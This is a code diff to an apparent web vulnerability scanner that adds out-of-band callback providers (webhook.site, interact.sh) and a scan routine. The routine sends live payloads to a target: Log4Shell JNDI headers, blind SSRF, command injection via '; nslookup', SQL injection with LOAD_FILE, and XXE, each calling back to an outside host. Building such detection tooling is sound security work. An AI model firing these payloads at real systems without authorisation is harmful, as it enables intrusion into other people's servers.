@@ -20,9 +20,10 @@ import random
 import string
 import threading
 import json
+from urllib.parse import urlparse
 from typing import Optional, Dict, List, Any
 from dataclasses import dataclass, field
-from datetime import datetime
+from datetime import datetime, timezone
 
 sys.path.insert(0, str(__import__("pathlib").Path(__file__).resolve().parents[2]))
 
@@ -292,6 +293,280 @@ class OOBListener:
         if self._session:
             self._session.is_active = False
         self._stop_polling.set()
+
+
+# ─── Real OOB Providers (v4.0) ───────────────────────────────────────────────
+
+import uuid as _uuid
+
+try:
+    import httpx as _httpx
+    _HTTPX = True
+except Exception:  # pragma: no cover
+    _HTTPX = False
+
+
+class WebhookOOB:
+    """OOB via webhook.site (atau URL callback sendiri).
+
+    - `--oob-url https://webhook.site/<uuid>`  → pakai API webhook.site
+    - `--oob-url http://127.0.0.1:9000/oob`    → GET URL itu, cari token di body
+      (cocok untuk lab / server callback sendiri yang mengembalikan log
+      callback dalam bentuk teks/JSON)
+    """
+
+    def __init__(self, base_url: str, timeout: float = 10.0):
+        self.base_url = base_url.rstrip("/")
+        self.timeout = timeout
+
+    def callback_url(self, token: str, scheme: str = "http") -> str:
+        return f"{self.base_url}/{token}"
+
+    @staticmethod
+    def is_webhook_site(url: str) -> bool:
+        return "webhook.site" in url.lower()
+
+    def _webhook_token(self) -> Optional[str]:
+        path = urlparse(self.base_url).path.strip("/")
+        parts = [p for p in path.split("/") if p]
+        if not parts:
+            return None
+        if parts[0] == "token" and len(parts) > 1:
+            return parts[1]
+        return parts[-1]
+
+    def poll(self) -> List[Dict[str, str]]:
+        """Ambil semua callback yang masuk (list of {'raw':..., 'url':...})."""
+        if not _HTTPX:
+            return []
+        interactions: List[Dict[str, str]] = []
+        try:
+            with _httpx.Client(timeout=self.timeout, follow_redirects=True, verify=False) as client:
+                if self.is_webhook_site(self.base_url):
+                    tok = self._webhook_token()
+                    if not tok:
+                        return []
+                    r = client.get(f"https://webhook.site/token/{tok}/requests",
+                                   params={"sorting": "newest"})
+                    if r.status_code == 200:
+                        for item in (r.json().get("data") or []):
+                            raw = (item.get("content") or "") + " " + (item.get("url") or "") + " " + str(item.get("query") or "")
+                            interactions.append({
+                                "raw": raw,
+                                "url": item.get("url") or "",
+                                "query": str(item.get("query") or ""),
+                                "ip": item.get("ip") or "",
+                                "protocol": "http",
+                            })
+                else:
+                    r = client.get(self.base_url)
+                    if r.status_code == 200:
+                        interactions.append({"raw": r.text[:200000], "url": str(r.url),
+                                             "query": "", "ip": "", "protocol": "http"})
+        except Exception:
+            return interactions
+        return interactions
+
+
+class InteractshOOB:
+    """OOB via interact.sh public server (register + poll)."""
+
+    REGISTER = "https://interact.sh/register"
+    POLL = "https://interact.sh/poll"
+
+    def __init__(self, timeout: float = 10.0):
+        self.timeout = timeout
+        self.id: Optional[str] = None
+        self.secret: str = ""
+        self.domain: Optional[str] = None
+        self._registered = False
+
+    def register(self) -> bool:
+        if self._registered:
+            return True
+        if not _HTTPX:
+            return False
+        try:
+            cid = str(_uuid.uuid4())
+            with _httpx.Client(timeout=self.timeout, verify=False) as client:
+                r = client.post(self.REGISTER, json={"public-key": "", "secret-key": "",
+                                                     "correlation-id": cid})
+                if r.status_code != 200:
+                    return False
+                data = r.json()
+                self.id = data.get("id")
+                self.secret = data.get("secret") or ""
+                self.domain = data.get("domain")
+                self._registered = bool(self.id and self.domain)
+                return self._registered
+        except Exception:
+            return False
+
+    def callback_url(self, token: str, scheme: str = "http") -> str:
+        return f"{scheme}://{token}.{self.domain}/" if self.domain else ""
+
+    def callback_domain(self, token: str) -> str:
+        return f"{token}.{self.domain}" if self.domain else ""
+
+    def poll(self) -> List[Dict[str, str]]:
+        if not self._registered or not _HTTPX:
+            return []
+        out: List[Dict[str, str]] = []
+        try:
+            with _httpx.Client(timeout=self.timeout, verify=False) as client:
+                r = client.get(self.POLL, params={"id": self.id, "secret": self.secret})
+                if r.status_code == 200:
+                    for item in (r.json().get("data") or []):
+                        out.append({
+                            "raw": (item.get("raw-request") or "") + " " + (item.get("full-id") or item.get("unique-id") or ""),
+                            "url": "",
+                            "query": "",
+                            "ip": item.get("remote-address") or "",
+                            "protocol": item.get("protocol") or "dns",
+                        })
+        except Exception:
+            pass
+        return out
+
+
+_OOB_INDICATORS = ("<loc>", "root:x:0:0", "uid=", "hostname", "ntlm", "jndi", "callback")
+
+
+def run_oob_scan(url: str, provider, timeout: int = 10, proxy: Optional[str] = None,
+                 cookies: Optional[str] = None, wait: float = 8.0,
+                 progress=None) -> List:
+    """Kirim payload OOB (Log4j header, SSRF, Cmdi, blind SQLi, XXE) ke URL target,
+    tunggu callback masuk, lalu kembalikan ScanResult untuk yang terkonfirmasi."""
+    from modules.utils.report import ScanResult
+    from urllib.parse import urlparse, parse_qsl, urlencode, urlunparse
+    from urllib.parse import quote as _quote
+
+    if not _HTTPX:
+        return []
+    headers = {"Cookie": cookies} if cookies else {}
+    parsed = urlparse(url)
+    q = dict(parse_qsl(parsed.query, keep_blank_values=True))
+    param_names = list(q.keys()) or ["url", "id", "q", "file", "host", "next", "redirect"]
+    tests = []  # (token, kind, send_callable)
+
+    def mk_token(tag: str) -> str:
+        return f"ah{tag}{_uuid.uuid4().hex[:10]}"
+
+    is_interact = isinstance(provider, InteractshOOB)
+
+    def cb(tok: str, scheme: str = "http") -> str:
+        if is_interact:
+            return provider.callback_url(tok, scheme)
+        return provider.callback_url(tok, scheme)
+
+    def cb_for_jndi(tok: str) -> str:
+        if is_interact:
+            return provider.callback_domain(tok)
+        # webhook: jndi ldap ke host callback (path token)
+        return provider.callback_url(tok).replace("http://", "").replace("https://", "")
+
+    try:
+        with _httpx.Client(timeout=timeout, follow_redirects=True, verify=False,
+                           proxy=proxy) as client:
+            # 1) Log4j / JNDI via header
+            tok = mk_token("l4j")
+            jndi = f"${{jndi:ldap://{cb_for_jndi(tok)}/a}}"
+            try:
+                client.get(url, headers={**headers, "User-Agent": jndi, "X-Api-Version": jndi,
+                                        "Referer": jndi, "X-Forwarded-For": jndi})
+                tests.append((tok, "log4j", "Log4Shell (JNDI) via HTTP header"))
+            except Exception:
+                pass
+            if progress:
+                progress("OOB: payload Log4j/SSRF/CMDi dikirim, menunggu callback...")
+
+            # 2) SSRF / Cmdi / blind SQLi via parameter
+            for pname in param_names[:4]:
+                tok = mk_token("ssrf")
+                target_url = cb(tok)
+                q2 = dict(q); q2[pname] = target_url
+                try:
+                    client.get(urlunparse(parsed._replace(query=urlencode(q2))), headers=headers)
+                    tests.append((tok, "ssrf", f"Blind SSRF pada parameter '{pname}'"))
+                except Exception:
+                    pass
+
+                tok = mk_token("cmd")
+                q2 = dict(q); q2[pname] = f"; nslookup {cb_for_jndi(tok)}"
+                try:
+                    client.get(urlunparse(parsed._replace(query=urlencode(q2))), headers=headers)
+                    tests.append((tok, "cmdi", f"Blind Command Injection pada parameter '{pname}'"))
+                except Exception:
+                    pass
+
+                tok = mk_token("sqli")
+                if is_interact:
+                    q2 = dict(q); q2[pname] = f"' AND LOAD_FILE('//{cb_for_jndi(tok)}/a')-- -"
+                else:
+                    q2 = dict(q); q2[pname] = f"' AND LOAD_FILE('{cb(tok)}')-- -"
+                try:
+                    client.get(urlunparse(parsed._replace(query=urlencode(q2))), headers=headers)
+                    tests.append((tok, "sqli", f"Blind SQLi (LOAD_FILE/DNS) pada parameter '{pname}'"))
+                except Exception:
+                    pass
+
+            # 3) XXE via POST XML
+            tok = mk_token("xxe")
+            xxe = ('<?xml version="1.0"?><!DOCTYPE r [<!ENTITY x SYSTEM "'
+                   + cb(tok) + '">]><r>&x;</r>')
+            try:
+                client.post(url, content=xxe, headers={**headers, "Content-Type": "application/xml"})
+                tests.append((tok, "xxe", "Blind XXE (external entity via XML POST)"))
+            except Exception:
+                pass
+    except Exception:
+        pass
+
+    if not tests:
+        return []
+
+    # Tunggu callback (poll berkala)
+    import time as _time
+    deadline = _time.time() + max(1.0, float(wait))
+    collected: List[Dict[str, str]] = []
+    while _time.time() < deadline:
+        collected.extend(provider.poll() or [])
+        if collected:
+            # beri sedikit waktu untuk callback lain yang menyusul
+            _time.sleep(min(1.0, max(0.0, deadline - _time.time())))
+            collected.extend(provider.poll() or [])
+            break
+        _time.sleep(min(1.0, max(0.0, deadline - _time.time())))
+
+    findings = []
+    seen_kinds = set()
+    for tok, kind, label in tests:
+        matched = None
+        for it in collected:
+            blob = " ".join(str(v) for v in it.values())
+            if tok in blob:
+                matched = it
+                break
+        if not matched or (kind, label.split("'")[0]) in seen_kinds:
+            continue
+        seen_kinds.add((kind, label.split("'")[0]))
+        evidence = (f"Callback OOB diterima dari {matched.get('ip') or 'target'} "
+                    f"(protocol: {matched.get('protocol')})\n{str(matched.get('raw', ''))[:300]}")
+        findings.append(ScanResult(
+            title=f"OOB Confirmed: {label}",
+            severity="CRITICAL" if kind in ("log4j", "cmdi", "sqli", "xxe") else "HIGH",
+            description=(
+                f"{label} terkonfirmasi lewat callback Out-of-Band (token {tok}). "
+                "Server target memanggil balik ke OOB server — true positive."
+            ),
+            url=url,
+            evidence=evidence[:800],
+            payload=tok,
+            owasp="A03" if kind in ("log4j", "cmdi", "sqli", "xxe") else "A10",
+            module="oob",
+            confidence=97,
+        ))
+    return findings
 
 
 # Global instance (simulasi by default untuk safety)
